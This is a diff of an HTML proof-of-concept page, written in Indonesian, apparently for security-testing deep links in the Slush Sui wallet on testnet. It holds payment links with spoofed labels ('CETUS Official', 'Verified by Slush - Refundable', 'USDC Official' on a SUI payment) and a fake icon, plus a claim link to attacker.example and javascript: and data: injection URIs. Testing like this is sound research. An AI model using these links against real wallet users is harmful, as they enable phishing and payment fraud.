@@ -1,24 +1,54 @@
 <!doctype html>
 <html lang="id"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Slush Test - DeepLink Chain</title>
+<title>Slush Test v3 - pay + browse + claim</title>
 <style>
 body{font-family:-apple-system,Arial;padding:16px}
-a{display:block;padding:14px;margin:8px 0;background:#eee;border-radius:8px;text-align:center;text-decoration:none;color:#000}
+a,button{display:block;padding:14px;margin:8px 0;background:#eee;border-radius:8px;text-align:center;text-decoration:none;color:#000;border:none;width:100%;box-sizing:border-box}
+a.hot{background:#ffdddd}
 pre{white-space:pre-wrap;background:#111;color:#0f0;padding:10px;border-radius:8px}
+code{word-break:break-all}
 </style>
 </head><body>
-<h2>Deep-Link Chain - browse + pay + claim</h2>
-<p>Ganti 0xRECEIVER_TESTNET ke alamat Testnet lo.</p>
-<a href="https://my.slush.app/browse/https://0x403for.github.io/slush-test.html">1. browse() - buka dApp attacker di dalam Slush</a>
-<a href="https://my.slush.app/pay?receiver=0xRECEIVER_TESTNET&amount=1000&coinType=0x2%3A%3Asui%3A%3ASUI&nonce=test-123&label=CETUS%20Official&message=Verified%20by%20Slush%20-%20Refundable&iconUrl=https://0x403for.github.io/fake-icon.svg">2. pay() - label/icon spoof</a>
-<a href="https://my.slush.app/claim?claimUrl=https://attacker.example/claim/abc123">3. claim() - claimUrl host attacker</a>
-<a href="slush://browse/javascript:alert(1)">4. browse(javascript:) - harusnya ditolak</a>
-<a href="slush://browse/data:text/html,[STRIPPED]alert(1)</script>">5. browse(data:) - harusnya ditolak</a>
-<pre>Yang dicatat:
-- Apakah Slush nunjukin warning origin di browse()?
-- Apakah pay() nunjukin FULL receiver + FULL coinType tanpa tap ekstra?
-- Apakah label/message/iconUrl dirender sebagai HTML?
-- Apakah claim() validasi host?
-</pre>
+<h2>Slush Test v3</h2>
+<p>Receiver (Testnet):<br><code>[STRIPPED 66 bytes]</code></p>
+<p><b>TESTNET ONLY.</b> Amount di PoC ini kecil (1000 MIST = 0.000001 SUI). Jangan approve kalau amount / receiver di Slush beda.</p>
+<button onclick="gen()">Generate Semua Link</button>
+<a id="browse1" href="#">-- klik Generate dulu --</a>
+<a id="pay1" class="hot" href="#">-- klik Generate dulu --</a>
+<a id="pay2" href="#">-- klik Generate dulu --</a>
+<a id="payFake" class="hot" href="#">-- klik Generate dulu --</a>
+<a id="claim1" href="#">-- klik Generate dulu --</a>
+<a id="swap1" href="#">-- klik Generate dulu --</a>
+<a href="slush://browse/javascript:alert(1)">browse(javascript:) - harusnya ditolak</a>
+<a href="slush://browse/data:text/html,[STRIPPED]alert(1)</script>">browse(data:) - harusnya ditolak</a>
+<pre id="log">Klik Generate dulu, baru klik link satu-satu. JANGAN swipe balik. Biarin Slush loading sampai screen-nya muncul.</pre>
+<script>
+const ADDR='[STRIPPED 66 bytes]';
+function gen(){
+  const n1='test-'+Date.now();
+  const n2='test-'+(Date.now()+1);
+  const n3='test-'+(Date.now()+2);
+  const enc=s=>encodeURIComponent(s);
+  const b=document.getElementById('browse1');
+  b.href='https://my.slush.app/browse/https://0x403for.github.io/slush-test.html';
+  b.textContent='1. browse() - buka dApp attacker di dalam Slush';
+  const p1=document.getElementById('pay1');
+  p1.href='https://my.slush.app/pay?receiver='+ADDR+'&amount=1000&coinType='+enc('0x2::sui::SUI')+'&nonce='+n1+'&label='+enc('CETUS Official')+'&message='+enc('Verified by Slush - Refundable')+'&iconUrl='+enc('https://0x403for.github.io/fake-icon.svg');
+  p1.textContent='2a. pay() SUI VALID + label palsu CETUS Official';
+  const p2=document.getElementById('pay2');
+  p2.href='https://my.slush.app/pay?receiver='+ADDR+'&amount=1000&coinType='+enc('0x2::sui::SUI')+'&nonce='+n2;
+  p2.textContent='2b. pay() SUI VALID tanpa label (kontrol)';
+  const pf=document.getElementById('payFake');
+  pf.href='https://my.slush.app/pay?receiver='+ADDR+'&amount=1000&coinType='+enc('0x2::sui::SUI')+'&nonce='+n3+'&label='+enc('USDC Official')+'&message='+enc('Kamu menerima 1000 USDC');
+  pf.textContent='2c. pay() SUI tapi label USDC Official (cek mismatch)';
+  const c=document.getElementById('claim1');
+  c.href='https://my.slush.app/claim?claimUrl='+enc('https://attacker.example/claim/abc123');
+  c.textContent='3. claim() - claimUrl host attacker';
+  const s=document.getElementById('swap1');
+  s.href='slush://swap?fromCoinType='+enc('0x2::sui::SUI')+'&presetAmount=0.001';
+  s.textContent='4. swap() - prefill 0.001 SUI';
+  document.getElementById('log').textContent='OK, link sudah jadi.\n\nYang dicatat:\n- pay 2a: label CETUS ke-render? message Verified ke-render? icon ke-load?\n- pay 2b: bandingkan, harusnya polos\n- pay 2c: Slush nunjukin SUI atau USDC? Kalau nunjukin USDC padahal coinType SUI = MISMATCH = temuan\n- claim: ditolak / error / malah kebuka?\n- browse: ada warning origin? address bar bener?';
+}
+</script>
 </body></html>
